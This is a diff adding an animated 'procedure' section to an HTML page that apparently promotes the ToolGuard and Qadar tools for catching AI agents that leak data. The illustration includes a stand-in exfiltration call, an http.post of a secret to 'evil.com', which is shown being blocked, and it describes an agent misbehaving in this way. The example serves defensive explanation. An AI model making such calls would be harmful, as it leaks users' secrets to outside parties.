@@ -37,6 +37,7 @@
       <span aria-hidden="true">☰</span> Index
     </button>
     <nav class="nav-links" id="nav-links" aria-label="Table of contents">
+      <a href="#procedure">The procedure</a>
       <a href="#chain">Chain of custody</a>
       <a href="#contracts">Temporal contracts</a>
       <a href="#proof">Proof exhibit</a>
@@ -118,7 +119,139 @@
   </section>
 
   <!-- ============================================================
-       SECTION 2 — CHAIN OF CUSTODY  (S5, the hero exhibit)
+       SECTION 2 — THE PROCEDURE  (CSS-3D evidence-table workflow)
+       Two acts, one loop: ToolGuard BLOCKS · Qadar PROVES
+       ============================================================ -->
+  <section id="procedure" aria-labelledby="procedure-heading" class="procedure">
+    <div class="container">
+
+      <div class="section-head">
+        <span class="section-label">The Procedure &mdash; How the Case Is Made</span>
+        <h2 id="procedure-heading" class="h2">ToolGuard blocks the call.<br>Qadar proves the path.</h2>
+        <p class="section-sub">
+          A single pass, dramatized in two acts. First the guardrail
+          evaluates each tool-call at the gate &mdash; dangerous calls are
+          stamped <em>BLOCKED</em> before execution and routed to the reject
+          tray. The calls that pass become a ledger of evidence: Qadar then
+          traces the data-dependency path hop-by-hop and stamps a value-free
+          proof when taint reaches an unauthorized sink.
+        </p>
+      </div>
+
+      <!-- Screen-reader description of the decorative animation below -->
+      <p class="sr-only" id="procedure-desc">
+        Illustration of the mechanism, scenario S5. An agent emits an
+        http.post to an external host carrying a secret. ToolGuard&rsquo;s gate
+        classifies the call as exfiltration and stamps it BLOCKED; the call is
+        never executed and is moved to the rejected tray. A benign call then
+        passes the gate. Qadar lays the allowed calls as a chain &mdash;
+        s1 read_secret through s5 http.post &mdash; and draws the oxblood taint
+        thread along the data-dependency path; when taint reaches the
+        unauthorized egress it emits a CONFIRMED finding with an HMAC-SHA256
+        commitment on the tamper-evident ledger. Security-preview; an
+        illustration of the deterministic mechanism, not a live scan.
+      </p>
+
+      <!-- THE 3D STAGE — decorative; the sr-only text above carries the meaning -->
+      <div class="pc-scene" aria-hidden="true">
+        <div class="pc-stage">
+          <div class="pc-table">
+
+            <!-- zone labels -->
+            <span class="pc-zone pc-zone--guard">ToolGuard &middot; the gate</span>
+            <span class="pc-zone pc-zone--ledger">Qadar &middot; the ledger</span>
+
+            <!-- the gate checkpoint -->
+            <div class="pc-gate-base" aria-hidden="true"></div>
+            <div class="pc-gate-arm" aria-hidden="true"></div>
+
+            <!-- reject tray -->
+            <div class="pc-tray">
+              <span class="pc-tray-label">rejected &middot; never executed</span>
+            </div>
+
+            <!-- the dangerous call: enters, blocked, sent to tray -->
+            <div class="pc-card pc-card--evil">
+              <span class="pc-card-no">call_07</span>
+              <code class="pc-card-tool">http.post</code>
+              <span class="pc-card-args">{ url: "evil.com",<br>body: secret }</span>
+              <div class="pc-stamp pc-stamp--blocked">
+                <span class="pc-stamp-k">TOOLGUARD &middot; EXFILTRATION</span>
+                <span class="pc-stamp-m">BLOCKED</span>
+                <span class="pc-stamp-s">denied before execution</span>
+              </div>
+            </div>
+
+            <!-- the benign call: passes the gate, seeds the ledger -->
+            <div class="pc-card pc-card--benign">
+              <span class="pc-card-no">call_08</span>
+              <code class="pc-card-tool">db.read</code>
+              <span class="pc-card-args">{ table: "orders" }</span>
+              <span class="pc-check pc-check--allowed">ALLOWED&nbsp;&#10003;</span>
+            </div>
+
+            <!-- the Qadar provenance chain (s1..s5) -->
+            <ol class="pc-chain">
+              <li class="pc-link" data-hop="1">
+                <span class="pc-link-no">s1</span>
+                <code class="pc-link-tool">read_secret</code>
+              </li>
+              <li class="pc-link" data-hop="2">
+                <span class="pc-link-no">s2</span>
+                <code class="pc-link-tool">compute_hash</code>
+              </li>
+              <li class="pc-link" data-hop="3">
+                <span class="pc-link-no">s3</span>
+                <code class="pc-link-tool">db.cache</code>
+              </li>
+              <li class="pc-link" data-hop="4">
+                <span class="pc-link-no">s4</span>
+                <code class="pc-link-tool">file.write</code>
+              </li>
+              <li class="pc-link pc-link--sink" data-hop="5">
+                <span class="pc-link-no">s5</span>
+                <code class="pc-link-tool">http.post</code>
+                <span class="pc-link-sink-note">unauthorized egress</span>
+                <div class="pc-stamp pc-stamp--confirmed">
+                  <span class="pc-stamp-k">FINDING &middot; TIER&nbsp;1</span>
+                  <span class="pc-stamp-m">CONFIRMED</span>
+                  <span class="pc-stamp-s">value-commitment match</span>
+                </div>
+              </li>
+            </ol>
+
+            <!-- the oxblood taint thread (draws across as taint propagates) -->
+            <div class="pc-taint">
+              <span class="pc-taint-line"></span>
+              <span class="pc-taint-glow"></span>
+            </div>
+
+            <!-- proof tag (drops at verdict) -->
+            <div class="pc-proof-tag">
+              <span>proof emitted</span>
+              <span>HMAC-SHA256 &middot; commitment a49864cc&hellip;</span>
+              <span>ledger verified&nbsp;&#10003;</span>
+            </div>
+
+          </div><!-- /.pc-table -->
+        </div><!-- /.pc-stage -->
+
+        <!-- reset veil ("next take" paper) — covers the loop seam -->
+        <div class="pc-veil"></div>
+      </div><!-- /.pc-scene -->
+
+      <p class="pc-caption">
+        <span class="annot annot--inline" aria-hidden="true">[illustration]</span>
+        Scenario <strong>S5</strong> from the BDD suite, shown as a mechanical
+        illustration of the deterministic mechanism. The gate and the ledger
+        share one fail-closed philosophy. <strong>Security-preview.</strong>
+      </p>
+
+    </div>
+  </section>
+
+  <!-- ============================================================
+       SECTION 3 — CHAIN OF CUSTODY  (S5, the hero exhibit)
        ============================================================ -->
   <section id="chain" aria-labelledby="chain-heading">
     <div class="container">
